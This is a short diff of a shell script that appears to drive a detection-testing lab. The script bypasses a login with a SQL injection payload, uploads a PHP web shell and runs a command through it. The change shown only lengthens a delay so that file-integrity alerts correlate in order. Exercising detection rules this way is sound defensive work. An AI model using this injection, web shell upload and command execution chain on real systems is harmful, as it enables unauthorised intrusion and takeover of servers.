@@ -11,6 +11,6 @@ curl -s -c "$j" -o /dev/null --get \
   --data-urlencode "username=admin' --" --data-urlencode "password=x" \
   "http://victim/login"
 curl -s -b "$j" -o /dev/null -F "file=@/attacks/payloads/shell.php;filename=${name}" "http://victim/upload"
-sleep 3
+sleep 10  # let realtime FIM report the new file (100140) before we invoke it (100141), so 100142 correlates in order
 curl -s "http://victim/uploads/${name}?cmd=id"
 echo
